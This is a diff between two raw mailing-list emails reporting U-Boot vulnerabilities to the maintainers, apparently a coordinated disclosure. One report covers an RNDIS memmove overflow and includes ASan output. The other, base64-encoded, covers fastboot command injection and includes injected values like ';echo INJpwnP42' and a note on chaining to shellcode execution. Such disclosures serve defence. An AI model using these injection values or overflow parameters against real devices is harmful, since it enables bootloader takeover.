+ =?big5?B?ZUdaWHUwb21jbkllOGtCV284VUFHWWVzd3R2VWlKZlYxMlg4SnNJWWhHUXdHbzdQ?=
+ =?big5?B?bFh1QUNvajVxRUthR1pTS3YrUlZQd29vTHFnUE1OUGtMbGczMWJuNk5GRDdUUDNU?=
+ =?big5?B?M1lSK2pNcXRxaCszcnVDaVprQmVxbmkvR1JuZXpzSXl6S3BmNzZaaWp3V05UdDN2?=
+ =?big5?B?NzJMYVVSRWJLZ3A0aDgxUnZhd2h4WTR5MVFkSlkxS0hnUS9oR2REQkRFWE1tbU1S?=
+ =?big5?B?WlJRWnc5NTBpTFhPdlp5clFLV0tqOU9SdmFoV1dNNkRjeHpMaVdtMjVNY3lJVE5j?=
+ =?big5?B?dHpXK3FkTlA3WHdGdDBBWXUrVHo5cmM3dTFLcEhyZWdEZ1hUcjU0eVlHblQyRXNJ?=
+ =?big5?B?MUtmYm1MU0ZjSHZKQzlsRkFxRVpTY0RYWFduNjBYeFl4cG5yanBnMUNFVnNIdXQy?=
+ =?big5?B?Q0RLd3FCZzJENlN2WkwzbTZVSWovM3NyTkxaaTNnSWwyL0hwKzhSMjVVN2hmOU8v?=
+ =?big5?B?UFFTNllRNnU1S0NVRHc0WEJoVnVOcGFudDhLUm1VY3hEUFRDS2l3UHJwampHaFFV?=
+ =?big5?Q?Oblz3dTNDI0bi1L59FdSrqoN?=
+x-ms-exchange-antispam-messagedata-1: 3aivMyfZyDv0AA==
 Content-Type: multipart/mixed;
- boundary="_004_LNXP123MB207580762F27B38A4623DCB5B95E2LNXP123MB2075GBRP_"
+ boundary="_004_LNXP123MB2075EFBF7A95E39FFD159BD6B95E2LNXP123MB2075GBRP_"
 X-Archived-By: <archiver.kernel.org>
 MIME-Version: 1.0
 X-OriginatorOrg: Adalogics.com
 X-MS-Exchange-CrossTenant-AuthAs: Internal
 X-MS-Exchange-CrossTenant-AuthSource: LNXP123MB2075.GBRP123.PROD.OUTLOOK.COM
-X-MS-Exchange-CrossTenant-Network-Message-Id: d9096779-6199-47e6-531d-08df5b55a2c2
-X-MS-Exchange-CrossTenant-originalarrivaltime: 16 Dec 2026 09:19:06.9791 (UTC)
+X-MS-Exchange-CrossTenant-Network-Message-Id: a59855b6-0d74-481f-2d9d-08df5b5507df
+X-MS-Exchange-CrossTenant-originalarrivaltime: 16 Dec 2026 09:14:47.1950 (UTC)
 X-MS-Exchange-CrossTenant-fromentityheader: Hosted
 X-MS-Exchange-CrossTenant-id: 4a262c48-49eb-487e-893b-c5902e6682ae
 X-MS-Exchange-CrossTenant-mailboxtype: HOSTED
-X-MS-Exchange-CrossTenant-userprincipalname: 10C286DeW9Jtlqg2Yr2Win5SZzGEZQADOxLbrG7pYErptPpMVpF0wS41HFKBiT1/byULJwKxYWNp735KR2fH3w==
+X-MS-Exchange-CrossTenant-userprincipalname: KKDAdr12KRRgnDrWHB2m7QVhoSd5LExiRDzxbyV/eIzMsZEciyv1e6XQDEB/H1NFaXBufps1ZHgllVoIQbxihQ==
 X-MS-Exchange-Transport-CrossTenantHeadersStamped: CW1P123MB7904
 X-Mailman-Approved-At: Wed, 16 Dec 2026 11:31:20 +0000
 X-BeenThere: u-boot@lists.u-boot-project.org
@@ -208,190 +215,137 @@ List-Subscribe: <https://lists.u-boot-project.org/mailman/listinfo/u-boot>,
  <mailto:u-boot-request@lists.u-boot-project.org?subject=subscribe>
 X-Spam-Status: No, score=-4.6 required=3.0 tests=BAYES_00,DKIM_SIGNED,
 	DKIM_VALID,DKIM_VALID_EF,HEADER_FROM_DIFFERENT_DOMAINS,HTML_MESSAGE,
-	MAILING_LIST_MULTI,MENTIONS_GIT_HOSTING,SPF_HELO_PASS,ZIPFILE
+	MAILING_LIST_MULTI,MENTIONS_GIT_HOSTING,SPF_HELO_PASS,SPF_PASS,ZIPFILE
 	autolearn=no autolearn_force=no version=4.0.1
 X-Spam-Checker-Version: SpamAssassin 4.0.1 (2024-03-26) on
 	aws-us-west-2-korg-listserv-alma10-1
 
---_004_LNXP123MB207580762F27B38A4623DCB5B95E2LNXP123MB2075GBRP_
+--_004_LNXP123MB2075EFBF7A95E39FFD159BD6B95E2LNXP123MB2075GBRP_
 Content-Type: multipart/alternative;
-	boundary="_000_LNXP123MB207580762F27B38A4623DCB5B95E2LNXP123MB2075GBRP_"
+	boundary="_000_LNXP123MB2075EFBF7A95E39FFD159BD6B95E2LNXP123MB2075GBRP_"
 
---_000_LNXP123MB207580762F27B38A4623DCB5B95E2LNXP123MB2075GBRP_
-Content-Type: text/plain; charset="Windows-1252"
-Content-Transfer-Encoding: quoted-printable
+--_000_LNXP123MB2075EFBF7A95E39FFD159BD6B95E2LNXP123MB2075GBRP_
+Content-Type: text/plain; charset="big5"
+Content-Transfer-Encoding: base64
 
-Hello,
+SGVsbG8sDQoNCkkgd2FudCB0byByZXBvcnQgYSBjb21tYW5kLWluamVjdGlvbiBidWcgaW4gYGRy
+aXZlcnMvZmFzdGJvb3QvZmJfY29tbWFuZC5jYDogdGhlIGZhc3Rib290IGNsaWVudCdzIHJhdyBg
+b2VtIHBhcnRjb25mYC9gb2VtIGJvb3RidXNgIHBhcmFtZXRlciBpcyBpbnRlcnBvbGF0ZWQgaW50
+byBhIGNvbnNvbGUgY29tbWFuZCBzdHJpbmcgYW5kIGV4ZWN1dGVkLCBzbyBhIGA7YCBpbiB0aGUg
+cGFyYW1ldGVyIHJ1bnMgYSBzZWNvbmQsIGF0dGFja2VyLWNob3NlbiBVLUJvb3QgY29tbWFuZC4N
+Cg0KQSBzZWxmLWNvbnRhaW5lZCByZXByb2R1Y2VyIGlzIGF0dGFjaGVkIChgQU5ULTIwMjYtQ0Iw
+M1NZWEQtZTJlLnppcGApOyBpdCBidWlsZHMgVS1Cb290IGZyb20geW91ciByZXBvc2l0b3J5IChw
+aW5uZWQgYXQgY29tbWl0IGA0OTZjYjY3NTk2Y2Y4M2EwYzc1YTljY2YxMzhjNmZiNDA2OWM3MzBm
+YCwgY3VycmVudCBgbWFpbmApIGFuZCBkZW1vbnN0cmF0ZXMgdGhlIGlzc3VlIGluIG9uZSBjb21t
+YW5kLg0KDQpUaGlzIGlzc3VlIHdhcyBmb3VuZCBieSBBbnRocm9waWMgdXNpbmcgQ2xhdWRlIHRv
+IHN0dWR5IHRoZSBzZWN1cml0eSBvZiBvcGVuLXNvdXJjZSBzb2Z0d2FyZTsgSSBhbSBmcm9tIEFk
+YSBMb2dpY3MgYW5kIGhhdmUgdmFsaWRhdGVkIGl0IG15c2VsZi4NCg0KIyMgU3VtbWFyeQ0KDQpg
+b2VtX3BhcnRjb25mKClgIGFuZCBgb2VtX2Jvb3RidXMoKWAgYnVpbGQgYSBjb25zb2xlIGNvbW1h
+bmQgd2l0aCBgc25wcmludGZgIGZyb20gdGhlIGZhc3Rib290IGNsaWVudCdzIHVuZXNjYXBlZCBz
+dHJpbmcgYW5kIHBhc3MgaXQgc3RyYWlnaHQgdG8gYHJ1bl9jb21tYW5kKClgLCB3aGljaCBzcGxp
+dHMgb24gYDtgLiBBIGNsaWVudC1zdXBwbGllZCBgOzxjb21tYW5kPmAgdGhlcmVmb3JlIGV4ZWN1
+dGVzIGFueSBVLUJvb3QgY29uc29sZSBjb21tYW5kLCBpbmRlcGVuZGVudCBvZiBgQ09ORklHX0ZB
+U1RCT09UX09FTV9SVU5gL2BDT05GSUdfRkFTVEJPT1RfVVVVX1NVUFBPUlRgLCB0aGUgb25seSBv
+cHRpb25zIHRoZSBLY29uZmlnIGhlbHAgdGV4dCB3YXJucyBhYm91dC4NCg0KRml2ZSBpbi10cmVl
+IGRlZmNvbmZpZ3MgZW5hYmxlIGBGQVNUQk9PVF9DTURfT0VNX1BBUlRDT05GYC9gX0JPT1RCVVNg
+IHdoaWxlIGxlYXZpbmcgYE9FTV9SVU5gL2BVVVVfU1VQUE9SVGAgb2ZmOiBgc3RtMzJtcDE1X2Rl
+ZmNvbmZpZ2AsIGBzdG0zMm1wMTVfdHJ1c3RlZF9kZWZjb25maWdgLCBgc3RtMzJtcDE1X2Jhc2lj
+X2RlZmNvbmZpZ2AsIGBzdG0zMm1wMTUtb2R5c3NleV9kZWZjb25maWdgLCBgc3RtMzJtcDEzX2Rl
+ZmNvbmZpZ2AuIEFuIGludGVncmF0b3IgZW5hYmxpbmcgb25seSB0aGUgIm1tYyBib290LXBhcnRp
+dGlvbiIvIm1tYyBib290IGNvbmZpZ3VyYXRpb24iIG9wdGlvbnMgcmVhc29uYWJseSBleHBlY3Rz
+IHRoZSBjb25zb2xlIHRvIHN0YXkgc2VhbGVkLg0KDQojIyBMb2NhdGlvbg0KDQotIGBvZW1fcGFy
+dGNvbmYoKWAgoVggYnVpbGRzIGFuZCBydW5zIGBtbWMgcGFydGNvbmYgJXggJXMgMGAgd2l0aCB0
+aGUgcmF3IGNsaWVudCBwYXJhbWV0ZXI6IFtgZHJpdmVycy9mYXN0Ym9vdC9mYl9jb21tYW5kLmNg
+IEw2NDMtTDY2OF0oaHR0cHM6Ly9naXRodWIuY29tL3UtYm9vdC91LWJvb3QvYmxvYi80OTZjYjY3
+NTk2Y2Y4M2EwYzc1YTljY2YxMzhjNmZiNDA2OWM3MzBmL2RyaXZlcnMvZmFzdGJvb3QvZmJfY29t
+bWFuZC5jI0w2NDMtTDY2OCkuDQotIGBvZW1fYm9vdGJ1cygpYCChWCBpZGVudGljYWwgcGF0dGVy
+biBmb3IgYG1tYyBib290YnVzICV4ICVzYDogW2Bkcml2ZXJzL2Zhc3Rib290L2ZiX2NvbW1hbmQu
+Y2AgTDY3MC1MNjk1XShodHRwczovL2dpdGh1Yi5jb20vdS1ib290L3UtYm9vdC9ibG9iLzQ5NmNi
+Njc1OTZjZjgzYTBjNzVhOWNjZjEzOGM2ZmI0MDY5YzczMGYvZHJpdmVycy9mYXN0Ym9vdC9mYl9j
+b21tYW5kLmMjTDY3MC1MNjk1KS4NCi0gYEZBU1RCT09UX0NNRF9PRU1fUEFSVENPTkZgL2BfQk9P
+VEJVU2AgS2NvbmZpZyBoZWxwLCB3aGljaCBwcm9taXNlcyBvbmx5IHRoZSBtbWMgc2lkZS1lZmZl
+Y3QsIHVubGlrZSBgRkFTVEJPT1RfT0VNX1JVTmAncyBleHBsaWNpdCBhcmJpdHJhcnktZXhlY3V0
+aW9uIHdhcm5pbmc6IFtgZHJpdmVycy9mYXN0Ym9vdC9LY29uZmlnYCBMMzEyLUwzMjVdKGh0dHBz
+Oi8vZ2l0aHViLmNvbS91LWJvb3QvdS1ib290L2Jsb2IvNDk2Y2I2NzU5NmNmODNhMGM3NWE5Y2Nm
+MTM4YzZmYjQwNjljNzMwZi9kcml2ZXJzL2Zhc3Rib290L0tjb25maWcjTDMxMi1MMzI1KS4NCg0K
+IyMgUm9vdCBDYXVzZQ0KDQpgYGBjDQovKiBkcml2ZXJzL2Zhc3Rib290L2ZiX2NvbW1hbmQuYywg
+Ym90aCBvZW1fcGFydGNvbmYoKS9vZW1fYm9vdGJ1cygpICovDQpjaGFyIGNtZGJ1ZlszMl07IC8q
+IDMyIGJ5dGVzOiB0cnVuY2F0ZXMgYW55IGNvbW1hbmQgb3ZlciAzMSBjaGFycyAqLw0Kc25wcmlu
+dGYoY21kYnVmLCBzaXplb2YoY21kYnVmKSwgIm1tYyBwYXJ0Y29uZiAleCAlcyAwIiwgbW1jX2Rl
+diwgY21kX3BhcmFtZXRlcik7DQpydW5fY29tbWFuZChjbWRidWYsIDApOyAvKiBydW5fY29tbWFu
+ZCgpIHNwbGl0cyBvbiAnOycgaW4gYm90aCB0aGUgaHVzaCBhbmQgc2ltcGxlIHBhcnNlcnMgKi8N
+CmBgYA0KDQpgY21kX3BhcmFtZXRlcmAgaXMgdGhlIHVuZmlsdGVyZWQgdGV4dCBhZnRlciBgOmAg
+aW4gdGhlIGZhc3Rib290IHBhY2tldC4gTm90aGluZyB3aGl0ZWxpc3RzLCBlc2NhcGVzLCBvciBs
+b2NrLXN0YXRlLWdhdGVzIGl0IGJlZm9yZSBgcnVuX2NvbW1hbmQoKWA7IGBmbGFzaGluZ19yZWZ1
+c2VfaWZfbG9ja2VkKClgIGlzIGEgc3R1YiB1bmxlc3MgYEZBU1RCT09UX0NNRF9GTEFTSElOR2Ag
+aXMgYWxzbyBlbmFibGVkLCB3aGljaCB0aGUgYWZmZWN0ZWQgZGVmY29uZmlncyBkbyBub3Qgc2V0
+Lg0KDQojIyBJbXBhY3QNCg0KQSBmYXN0Ym9vdCBjbGllbnQgdGhhdCByZWFjaGVzIGBvZW0gcGFy
+dGNvbmZgL2BvZW0gYm9vdGJ1c2AgZXhlY3V0ZXMgYW4gYXJiaXRyYXJ5IHNlY29uZCBVLUJvb3Qg
+Y29uc29sZSBjb21tYW5kLiBDaGFpbmVkIHdpdGggYSBwcmlvciBmYXN0Ym9vdCBgZG93bmxvYWRg
+IG9mIHNoZWxsY29kZSB0byBgQ09ORklHX0ZBU1RCT09UX0JVRl9BRERSYCBhbmQgYGdvIDxhZGRy
+PmAgKGRlZmF1bHQtZW5hYmxlZCBgQ01EX0dPYCksIHRoaXMgcmVhY2hlcyBmdWxsIGNvZGUgZXhl
+Y3V0aW9uIGF0IGJvb3Rsb2FkZXIgcHJpdmlsZWdlOyBJIGRlbW9uc3RyYXRlZCB0aGUgaW5qZWN0
+aW9uIHByaW1pdGl2ZSBpdHNlbGYgd2l0aCBhIGJlbmlnbiBgZWNob2AgcmF0aGVyIHRoYW4gYW4g
+YWN0dWFsIGBnb2AganVtcCwgc28gSSBoYXZlIG5vdCByZS10ZXN0ZWQgdGhhdCBmaW5hbCBzdGVw
+LiBUaGUgYXR0YWNrZXIgbXVzdCBhbHJlYWR5IGhhdmUgVVNCIG9yIGZhc3Rib290LVRDUC9VRFAg
+YWNjZXNzIHRvIGEgZGV2aWNlIGluIGZhc3Rib290IG1vZGUuIEkgbGVhdmUgdGhlIGZpbmFsIHNl
+dmVyaXR5IHRvIHlvdS4NCg0KIyMgUmVhY2hhYmlsaXR5IC8gU2NvcGUNCg0KQWxsIHRocmVlIGZh
+c3Rib290IHRyYW5zcG9ydHMgKFVTQiBnYWRnZXQsIFRDUCwgVURQKSBmdW5uZWwgdGhlIHJhdyBj
+bGllbnQgc3RyaW5nIGludG8gdGhlIHNhbWUgYGZhc3Rib290X2hhbmRsZV9jb21tYW5kKClgIKH3
+IGBvZW1fcGFydGNvbmZgL2BvZW1fYm9vdGJ1c2AsIHdpdGggbm8gcGVyLXRyYW5zcG9ydCBzYW5p
+dGl6YXRpb24uIGBjbWRidWZgIGlzIDMyIGJ5dGVzLCBzbyB0aGUgY29tcG9zZWQgY29tbWFuZCB0
+cnVuY2F0ZXMgYXQgMzEgY2hhcmFjdGVycyChWCB2aXNpYmxlIGJlbG93IKFYIGJ1dCBzaG9ydCBj
+b21tYW5kcyBsaWtlIGBnbyA8YWRkcj5gIG9yIGBlY2hvYCBmaXQgZWFzaWx5Lg0KDQojIyBWYWxp
+ZGF0ZWQgRXZpZGVuY2UNCg0KU2FuZGJveCBVLUJvb3QgYnVpbGQgYXQgdGhlIHBpbm5lZCBjb21t
+aXQsIHdpdGggYEZBU1RCT09UX0NNRF9PRU1fUEFSVENPTkZgL2BfQk9PVEJVU2Agb24gYW5kIGBG
+QVNUQk9PVF9PRU1fUlVOYC9gVVVVX1NVUFBPUlRgIG9mZiwgZHJpdmVuIG92ZXIgZmFzdGJvb3Qt
+VURQOg0KDQpgYGBjb25zb2xlDQpFeGVjdXRlOiBtbWMgcGFydGNvbmYgMCAwIDAgICAgICAgICAg
+ICA8LSBiZW5pZ24gY29udHJvbDogbm8gbWFya2VyDQpFeGVjdXRlOiBtbWMgcGFydGNvbmYgMCAw
+O2VjaG8gSU5KcHduUDQyDQpJTkpwd25QNDIgICAgICAgICAgICAgICAgICAgICAgICAgICAgICA8
+LSBpbmplY3RlZCBjb21tYW5kIGV4ZWN1dGVkDQpFeGVjdXRlOiBtbWMgYm9vdGJ1cyAwIDA7ZWNo
+byBJTkpwd25CNDINCklOSnB3bkI0Mg0KYGBgDQoNCkVhY2ggbWFya2VyIGFwcGVhcnMgZXhhY3Rs
+eSBvbmNlLCBvbmx5IGluIHRoZSBpbmplY3RlZCBydW5zOyB0aGUgYmVuaWduIGNvbnRyb2wgcnVs
+ZXMgb3V0IGFueSBvdGhlciBzb3VyY2Ugb2YgdGhlIG91dHB1dC4NCg0KIyMgUmVwcm9kdWNlciAo
+YXR0YWNoZWQ6IGBBTlQtMjAyNi1DQjAzU1lYRC1lMmUuemlwYCkNCg0KYGBgY29uc29sZQ0KdW56
+aXAgQU5ULTIwMjYtQ0IwM1NZWEQtZTJlLnppcCAmJiBjZCBBTlQtMjAyNi1DQjAzU1lYRA0KZG9j
+a2VyIGJ1aWxkIC10IGFudC0yMDI2LWNiMDNzeXhkIHJlcHJvZHVjZXIvDQpkb2NrZXIgcnVuIC0t
+cm0gYW50LTIwMjYtY2IwM3N5eGQNCmBgYA0KDQpUaGUgY29udGFpbmVyIGJ1aWxkcyB0aGUgVS1C
+b290IGBzYW5kYm94YCB0YXJnZXQgYXQgdGhlIHBpbm5lZCBjb21taXQgd2l0aCBzdG9jayBgZ2Nj
+YCAodGhpcyBpcyBhIGxvZ2ljIGJ1Zywgbm90IGEgbWVtb3J5LXNhZmV0eSBvbmUsIHNvIG5vIHNh
+bml0aXplciBpcyBuZWVkZWQpLCBicmluZ3MgaXQgdXAgYXMgYSBmYXN0Ym9vdC1vdmVyLVVEUCB0
+YXJnZXQgb24gbG9vcGJhY2ssIGFuZCBzZW5kcyBvbmUgYmVuaWduIGNvbnRyb2wgcGx1cyB0d28g
+aW5qZWN0ZWQgcGFyYW1ldGVycy4gYHRyaWdnZXIucHlgIHNwZWFrcyB0aGUgcmVhbCBmYXN0Ym9v
+dC1VRFAgd2lyZSBwcm90b2NvbCB1c2VkIGJ5IGBuZXQvZmFzdGJvb3RfdWRwLmNgLCBzbyB0aGUg
+Y2xpZW50IHN0cmluZyByZWFjaGVzIGBmYXN0Ym9vdF9oYW5kbGVfY29tbWFuZCgpYCBleGFjdGx5
+IGFzIGEgVVNCLSBvciBUQ1AtYXR0YWNoZWQgY2xpZW50J3Mgd291bGQ7IG9ubHkgdGhlIHRyYW5z
+cG9ydCBkaWZmZXJzLCBzaW5jZSB0aGUgc2FuZGJveCB0YXJnZXQgaGFzIG5vIFVTQiBkZXZpY2Ug
+Y29udHJvbGxlci4gRXZlcnl0aGluZyBydW5zIGluc2lkZSB0aGUgY29udGFpbmVyLg0KDQojIyBE
+aXNjbG9zdXJlLCBDcmVkaXQgYW5kIE9TUyBTY2FubmVyDQoNCkZvdW5kIGJ5IEFudGhyb3BpYyB1
+c2luZyBDbGF1ZGUgdG8gc3R1ZHkgdGhlIHNlY3VyaXR5IG9mIG9wZW4tc291cmNlIHNvZnR3YXJl
+LCB2YWxpZGF0ZWQgbWFudWFsbHkgYnkgQWRhIExvZ2ljcy4gUGxlYXNlIGNyZWRpdCBDbGF1ZGUg
+YW5kIEFkYSBMb2dpY3MuDQoNClRoaXMgZGlzY2xvc3VyZSBmb2xsb3dzIEFudGhyb3BpYydzIGNv
+b3JkaW5hdGVkIHZ1bG5lcmFiaWxpdHkgZGlzY2xvc3VyZSBwb2xpY3kgKGh0dHBzOi8vd3d3LmFu
+dGhyb3BpYy5jb20vY29vcmRpbmF0ZWQtdnVsbmVyYWJpbGl0eS1kaXNjbG9zdXJlLCA5MC1kYXkp
+Lg0KDQpPU1MgU2Nhbm5lciBpcyBhIHNlcnZpY2UgYnkgQW50aHJvcGljIHRvIHNjYW4gb3Blbi1z
+b3VyY2UgcmVwb3NpdG9yaWVzIGZvciBzZWN1cml0eSB2dWxuZXJhYmlsaXRpZXMuIFByb2plY3Rz
+IHRoYXQgam9pbiB3aWxsIHJlY2VpdmUgdGhvcm91Z2gsIHBlcmlvZGljIHNlY3VyaXR5IHNjYW5z
+IGJ5IG91ciBzdHJvbmdlc3QgbW9kZWxzIGF0IG5vIGNvc3QuIE1haW50YWluZXJzIHJlY2VpdmUg
+YnVnIHJlcG9ydHMgaW5jbHVkaW5nIHJlcHJvZHVjZXJzIGFuZCBwcm9wb3NlZCBwYXRjaGVzLCB0
+cmlhZ2VkIGFjY29yZGluZyB0byBhIHRocmVhdCBtb2RlbCB0aGV5IHNwZWNpZnkuDQoNCkVucm9s
+bGluZyBpcyBzZWxmLXNlcnZlLCBhbGwgYSBtYWludGFpbmVyIG5lZWRzIHRvIGRvIGlzIG9wZW4g
+YSBQUiBhdCBnaXRodWIuY29tL2FudGhyb3BpY3Mvb3NzLXNjYW5uZXIuDQoNCnJlZC5hbnRocm9w
+aWMuY29tL29zcy1zY2FubmVyDQoNCktpbmQgcmVnYXJkcywNClN0ZXBoYW4NCkFEQSBMb2dpY3Mg
+THRkIGlzIHJlZ2lzdGVyZWQgaW4gRW5nbGFuZC4gTm86IDExNjI0MDc0Lg0KUmVnaXN0ZXJlZCBv
+ZmZpY2U6IDI2NiBCYW5idXJ5IFJvYWQsIFBvc3QgQm94IDI5MiwNCk9YMiA3REwsIE94Zm9yZCwg
+T3hmb3Jkc2hpcmUgLCBVbml0ZWQgS2luZ2RvbQ0K
 
-I want to report a buffer overflow in the USB RNDIS gadget: `rndis_rm_hdr()=
-` takes `DataOffset`/`DataLength` straight from the host's RNDIS header and=
- does `memmove(buf, buf + offs, len)` with `len` unbounded, into a fixed 15=
-36-byte `.bss` slot.
-
-A self-contained reproducer is attached (`ANT-2026-KBF66K68-e2e.zip`), buil=
-t at pinned commit `496cb67596cf83a0c75a9ccf138c6fb4069c730f` (current `mai=
-n` HEAD).
-
-This issue was found by Anthropic using Claude to study the security of ope=
-n-source software; I am from Ada Logics and have validated it myself.
-
-## Summary
-
-`buf` is `req->buf =3D net_rx_packets[0]`, a 1536-byte `PKTSIZE_ALIGN` slot=
- in the static `.bss` array `net_pkt_buf[]`. `DataLength=3D0x8000` drives a=
- ~32 KB `memmove` over it: both write (dest) and read (src) ranges leave th=
-e object, overflowing adjacent `net_pkt_buf[]` slots and `.bss` globals, in=
-cluding function pointers like `udp_packet_handler`/`arp_packet_handler` us=
-ed by later dispatch.
-
-`offs` is an `int` derived from a host `u32` `DataOffset`; `offs >=3D lengt=
-h` is a signed compare, so a large `DataOffset` makes `offs` negative and b=
-ypasses it, adding control over placement to control over length.
-
-## Location
-
-- `rndis_rm_hdr` =97 unchecked `len`/`offs` feed the `memmove`: [`drivers/u=
-sb/gadget/rndis.c` L1256-L1281](https://github.com/u-boot/u-boot/blob/496cb=
-67596cf83a0c75a9ccf138c6fb4069c730f/drivers/usb/gadget/rndis.c#L1256-L1281)=
-.
-- `rx_complete` =97 supplies `req->buf =3D net_rx_packets[0]` and calls `rn=
-dis_rm_hdr` before its own size check: [`drivers/usb/gadget/ether.c` L1505-=
-L1533](https://github.com/u-boot/u-boot/blob/496cb67596cf83a0c75a9ccf138c6f=
-b4069c730f/drivers/usb/gadget/ether.c#L1505-L1533).
-
-## Root Cause
-
-```c
-/* drivers/usb/gadget/rndis.c */
-offs =3D get_unaligned_le32(tmp++) + 8;
-if (offs >=3D length)               /* signed compare: huge DataOffset -> n=
-egative offs bypasses this */
-    return -EOVERFLOW;
-
-len =3D get_unaligned_le32(tmp++);  /* host DataLength, used as-is below */
-if (len + sizeof(struct rndis_packet_msg_type) !=3D length)
-    debug(...);                   /* mismatch only logged, never rejected *=
-/
-
-memmove(buf, buf + offs, len);    /* len unbounded against buf's real size =
-*/
-```
-
-```c
-/* drivers/usb/gadget/ether.c, rx_complete() */
-int length =3D rndis_rm_hdr(req->buf, req->actual);   /* memmove already ra=
-n */
-if (req->actual < ETH_HLEN || PKTSIZE_ALIGN < req->actual) {  /* checked to=
-o late */
-```
-
-Neither check bounds the copy: the `debug()` branch never rejects, and `rx_=
-complete()`'s size check runs only after `rndis_rm_hdr()` has already execu=
-ted, against `req->actual` =97 independent of the host's `DataLength`.
-
-## Impact
-
-A malicious host controls both the size and (via signed `offs`) the placeme=
-nt of a `memmove` into `.bss`, corrupting adjacent `net_pkt_buf[]` slots an=
-d dispatched function pointers. On a bootloader with no ASLR or stack canar=
-ies, that could give the host code execution; I have not built or run an ex=
-ploit chain, so this is reasoned from the code, not demonstrated. `DataOffs=
-et=3D0` gives a less-controlled overwrite than negative `offs`; I have not =
-characterised that difference further. I leave the final severity to you.
-
-## Reachability / Scope
-
-Requires attacker-controlled USB host access to a device running the RNDIS =
-gadget, built with `CONFIG_USB_ETH_RNDIS`. No in-tree defconfig enables it =
-(a Kconfig choice against CDC, no default); 37 enable `CONFIG_USB_ETHER` in=
-stead =97 so today this affects out-of-tree/vendor configs, not any board U=
--Boot ships, a mitigating factor worth confirming yourselves. Reproduced ag=
-ainst upstream `main` at the pinned commit above; I have not tested any rel=
-eased tag.
-
-## Validated Evidence
-
-Unit harness linking the real, unmodified `rndis.o` (built by U-Boot's own =
-kbuild from `sandbox_defconfig` with `CONFIG_USB_ETH_RNDIS=3Dy` and ASan) a=
-gainst a 1536-byte global sized like `net_rx_packets[0]`:
-
-```console
-[CONTROL] well-formed: DataOffset=3D36 (offs=3D44), DataLength=3D20, len=3D=
-64
-[CONTROL] rndis_rm_hdr returned 44 -- no overflow, as expected
-
-[ATTACK] forged DataLength=3D0x8000 (32768), DataOffset=3D36 (offs=3D44), l=
-en=3D64
-=3D=3D10=3D=3DERROR: AddressSanitizer: global-buffer-overflow on address 0x=
-647ecc028260
-READ of size 32768 at 0x647ecc028260 thread T0
-    #1 0x647ecbabb9f8 in rndis_rm_hdr /src/repo/drivers/usb/gadget/rndis.c:=
-1280:2
-0x647ecc028260 is located 0 bytes after global variable 'rx_slot' ... of si=
-ze 1536
-SUMMARY: AddressSanitizer: global-buffer-overflow .../rndis.c:1280:2 in rnd=
-is_rm_hdr
-=3D=3D10=3D=3DABORTING
-```
-
-ASan validates the `memmove` source first, hence the READ heading, but both=
- operands are out of bounds: write (dest =3D `buf`) overflows by 31232 byte=
-s, read (src =3D `buf+44`) by 31276 bytes =97 the host-controlled-size out-=
-of-bounds *write* is the primitive that matters. The control run returns cl=
-eanly, isolating the overflow to the forged `DataLength`.
-
-This is a unit test of the real `rndis_rm_hdr()`; sandbox has no USB device=
--controller emulation, so the full host-to-gadget path is argued from the c=
-ode above, not reproduced end-to-end.
-
-## Reproducer (attached: `ANT-2026-KBF66K68-e2e.zip`)
-
-```console
-unzip ANT-2026-KBF66K68-e2e.zip && cd ANT-2026-KBF66K68
-docker build -t ant-2026-kbf66k68 reproducer/
-docker run --rm ant-2026-kbf66k68
-```
-
-The container clones `u-boot/u-boot`, checks out the pinned commit, configu=
-res `sandbox_defconfig` with `CONFIG_USB_ETH_RNDIS=3Dy`, compiles the real =
-`rndis.o` with ASan, and links it against the harness above via `--gc-secti=
-ons` (only `rndis_rm_hdr` is kept, nothing stubbed). Everything runs inside=
- the container.
-
-## Credit, Disclosure and OSS Scanner
-
-Found by Anthropic using Claude to study the security of open-source softwa=
-re, validated manually by Ada Logics.
-
-This disclosure follows Anthropic's coordinated vulnerability disclosure po=
-licy (https://www.anthropic.com/coordinated-vulnerability-disclosure, 90-da=
-y).
-
-OSS Scanner is a service by Anthropic to scan open-source repositories for =
-security vulnerabilities. Projects that join will receive thorough, periodi=
-c security scans by our strongest models at no cost. Maintainers receive bu=
-g reports including reproducers and proposed patches, triaged according to =
-a threat model they specify.
-
-Enrolling is self-serve, all a maintainer needs to do is open a PR at githu=
-b.com/anthropics/oss-scanner.
-
-red.anthropic.com/oss-scanner
-
-Kind regards,
-Stephan
-ADA Logics Ltd is registered in England. No: 11624074.
-Registered office: 266 Banbury Road, Post Box 292,
-OX2 7DL, Oxford, Oxfordshire , United Kingdom
-
---_000_LNXP123MB207580762F27B38A4623DCB5B95E2LNXP123MB2075GBRP_
-Content-Type: text/html; charset="Windows-1252"
+--_000_LNXP123MB2075EFBF7A95E39FFD159BD6B95E2LNXP123MB2075GBRP_
+Content-Type: text/html; charset="big5"
 Content-Transfer-Encoding: quoted-printable
 
 <html>
 <head>
-<meta http-equiv=3D"Content-Type" content=3D"text/html; charset=3DWindows-1=
-252">
+<meta http-equiv=3D"Content-Type" content=3D"text/html; charset=3Dbig5">
 <style type=3D"text/css" style=3D"display:none;"> P {margin-top:0;margin-bo=
 ttom:0;} </style>
 </head>
@@ -408,10 +362,11 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-I want to report a buffer overflow in the USB RNDIS gadget: `rndis_rm_hdr()=
-` takes `DataOffset`/`DataLength` straight from the host's RNDIS header and=
- does `memmove(buf, buf + offs, len)` with `len` unbounded, into a fixed 15=
-36-byte `.bss` slot.</div>
+I want to report a command-injection bug in `drivers/fastboot/fb_command.c`=
+: the fastboot client's raw `oem partconf`/`oem bootbus` parameter is inter=
+polated into a console command string and executed, so a `;` in the paramet=
+er runs a second, attacker-chosen
+ U-Boot command.</div>
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
@@ -420,9 +375,10 @@ olor: rgb(0, 0, 0);">
 <div class=3D"elementToProof" style=3D"font-family: Aptos, Aptos_EmbeddedFo=
 nt, Aptos_MSFontService, Calibri, Helvetica, sans-serif; font-size: 11pt; c=
 olor: rgb(0, 0, 0);">
-A self-contained reproducer is attached (`ANT-2026-KBF66K68-e2e.zip`), buil=
